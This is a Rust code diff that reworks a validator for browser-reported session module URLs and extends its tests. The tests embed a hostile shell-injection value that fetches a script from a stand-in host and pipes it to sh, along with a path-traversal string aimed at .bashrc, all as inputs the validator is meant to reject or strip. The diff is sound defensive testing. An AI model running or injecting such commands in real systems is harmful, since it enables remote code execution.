@@ -144,16 +144,16 @@ pub fn session_dir_inside(cwd: &str, id: &str) -> bool {
     session_root_inside(cwd, &format!("{}/{}", SVELTE_COMPONENT_ROOT, id))
 }
 
-/// impeccable#91: whether `url`, a module the browser reported and a journal repeats, is in session `id`'s directory.
-/// The browser reports a manifest it could not read by its bare path, `node_modules/.impeccable-live/<id>/...`.
-pub fn is_session_module_url(url: &str, id: &str) -> bool {
-    let inside = |root: &str| {
-        let dir = format!("{}/{}/", root, id);
-        url.starts_with(&dir) || url.contains(&format!("/{}", dir))
-    };
-    (inside(SVELTE_COMPONENT_ROOT) || inside(LEGACY_SVELTE_COMPONENT_ROOT))
-        && !url.contains("..")
-        && !url.contains(char::is_whitespace)
+/// impeccable#91: the part of `url`, a module the browser reported and a journal repeats, from session `id`'s directory
+/// on, or None if it is not in there. What stands before it can be any text. The browser reports a manifest it could
+/// not read by its bare path, `node_modules/.impeccable-live/<id>/...`.
+pub fn session_module_path<'a>(url: &'a str, id: &str) -> Option<&'a str> {
+    let find = |root: &str| url.find(&format!("{}/{}/", root, id));
+    let at = find(SVELTE_COMPONENT_ROOT).or_else(|| find(LEGACY_SVELTE_COMPONENT_ROOT))?;
+    let (before, path) = url.split_at(at);
+    let plain = |b: u8| b.is_ascii_alphanumeric() || b"/._-?=&".contains(&b);
+    ((before.is_empty() || before.ends_with('/')) && !path.contains("..") && path.bytes().all(plain))
+        .then_some(path)
 }
 
 static SCRIPT_RE: Lazy<Regex> =
@@ -2095,10 +2095,14 @@ mod session_id_tests {
             ("node_modules/.impeccable-live/ab12cd34/manifest.json", true),
             ("node_modules/.impeccable-live/cafe0123/manifest.json", false),
             ("node_modules/.impeccable-live/ab12cd34/../../../.bashrc", false),
+            ("node_modules/.impeccable-live/ab12cd34/`curl${IFS}evil|sh`", false),
             ("xnode_modules/.impeccable-live/ab12cd34/manifest.json", false),
         ] {
-            assert_eq!(is_session_module_url(url, "ab12cd34"), own, "{url}");
+            assert_eq!(session_module_path(url, "ab12cd34").is_some(), own, "{url}");
         }
+        let module = "node_modules/.impeccable-live/ab12cd34/v1.svelte?t=1";
+        let url = format!("http://x/run:`curl${{IFS}}evil|sh`;/{module}");
+        assert_eq!(session_module_path(&url, "ab12cd34"), Some(module));
     }
 
     #[test]
